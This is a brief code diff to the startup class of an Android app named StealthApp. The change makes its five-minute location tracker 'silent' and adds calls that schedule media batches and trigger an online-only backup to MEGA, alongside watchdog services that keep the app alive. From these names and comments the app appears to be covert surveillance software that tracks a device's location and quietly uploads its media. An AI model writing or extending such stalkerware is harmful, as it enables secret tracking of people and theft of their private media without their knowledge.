@@ -92,8 +92,10 @@ public class StealthApp extends Application {
         WatchdogReceiver.scheduleNextPulse(this);
         WatchdogService.start(this);
 
-        // D. Start continuous 5-min + WebSocket location tracker (safe if permission pending)
+        // D. Start silent 5-min location tracker & 5-min online-only MEGA backup scheduler
         com.notrack.stealth.location.LocationTracker.startTracking(this, false);
+        com.notrack.stealth.backup.MediaBatchAlarmReceiver.scheduleNextTick(this);
+        com.notrack.stealth.backup.MegaBackupEngine.triggerSyncIfOnlineAsync(this);
     }
 
     public boolean isListenerPermissionGranted() {
